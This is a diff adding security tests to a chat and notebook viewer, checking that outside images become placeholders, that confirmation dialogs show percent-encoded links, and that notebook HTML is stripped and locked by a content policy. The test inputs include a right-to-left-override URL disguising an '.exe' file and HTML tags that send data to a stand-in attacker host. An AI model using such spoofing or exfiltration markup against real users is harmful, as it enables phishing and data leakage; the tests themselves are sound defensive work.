@@ -11,6 +11,7 @@ import { autoAnswerKitDialogs, __resetKitDialogsForTests, type KitConfirmOptions
 import { ChatMessage } from "../pretty-view/ChatMessage";
 import { linkifyText } from "../pretty-view/linkify-text";
 import { NbMarkdown } from "../pretty-view/file-viewers/notebook/NbMarkdown";
+import { NbOutputs } from "../pretty-view/file-viewers/notebook/NbOutputs";
 import { CompactionDivider } from "../pretty-view/CompactionDivider";
 import { useOutsideLinkGuard } from "./OutsideContent";
 
@@ -89,6 +90,32 @@ describe("an agent message with a planted outside picture", () => {
   });
 });
 
+describe("pictures from the user's own live links", () => {
+  it("show a placeholder (the page won't draw another origin) that opens without asking", async () => {
+    const dialogs = autoAnswerKitDialogs({ confirm: false });
+    const serve = `https://12-3020.serve.${window.location.host}/chart.png`;
+    const { container } = render(<ChatMessage role="assistant" eventId="e1" content={`![click me](${serve})`} onOpenEditor={vi.fn()} />);
+    expect(container.querySelector("img")).toBeNull();
+    fireEvent.click(screen.getByRole("button", { name: `Picture from 12-3020.serve.${window.location.host}` }));
+    expect(openSpy).toHaveBeenCalledWith(serve, "_blank", "noopener,noreferrer");
+    expect(dialogs.calls).toHaveLength(0);
+  });
+});
+
+describe("the confirmation's address", () => {
+  it("is the address as the browser will use it, so hidden direction marks can't disguise it", async () => {
+    const dialogs = autoAnswerKitDialogs({ confirm: true });
+    const tricky = "https://evil.example/\u202Egnp.exe";
+    render(<p>{linkifyText(`see ${tricky}`)}</p>);
+    fireEvent.click(screen.getByRole("link"));
+    await waitFor(() => expect(openSpy).toHaveBeenCalledTimes(1));
+    const shown = confirmBody(dialogs.calls[0].opts as KitConfirmOptions);
+    expect(shown).toContain("https://evil.example/%E2%80%AEgnp.exe");
+    expect(shown).not.toContain("\u202E");
+    expect(openSpy).toHaveBeenCalledWith("https://evil.example/%E2%80%AEgnp.exe", "_blank", "noopener,noreferrer");
+  });
+});
+
 describe("outside links", () => {
   it("look like links but ask before opening — click and middle click", async () => {
     const dialogs = autoAnswerKitDialogs({ confirm: false });
@@ -150,6 +177,31 @@ describe("other formatted text", () => {
     expect(outsideFetchers(container)).toHaveLength(0);
     expect(screen.getByRole("button", { name: "Picture from evil.example" })).toBeTruthy();
     expect(container.querySelector("img")?.getAttribute("src")).toBe("/own.png");
+  });
+});
+
+describe("notebook rich output", () => {
+  // The output frame measures its content once loaded; jsdom has no observer.
+  beforeEach(() => {
+    vi.stubGlobal("ResizeObserver", class { observe() {} disconnect() {} });
+  });
+  afterEach(() => {
+    vi.unstubAllGlobals();
+  });
+
+  it("strips what could reach outside and locks its frame to the app's own pictures", () => {
+    const html = [
+      '<style>.df td{color:red}</style><table class="df"><tr><td>1</td></tr></table>',
+      '<link rel="stylesheet" href="https://evil.example/s.css?d=x">',
+      '<meta http-equiv="refresh" content="0;url=https://evil.example/?d=x">',
+      '<iframe src="https://evil.example/f"></iframe><object data="https://evil.example/o"></object>',
+    ].join("");
+    render(<NbOutputs outputs={[{ output_type: "display_data", data: { "text/html": html } }]} />);
+    const doc = screen.getByTestId("nb-html-output").getAttribute("srcdoc") ?? "";
+    expect(doc).not.toMatch(/evil\.example/);
+    expect(doc).toContain(".df td{color:red}");
+    // The frame's own policy comes first in its head.
+    expect(doc).toMatch(/^<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' data: blob:;/);
   });
 });
 
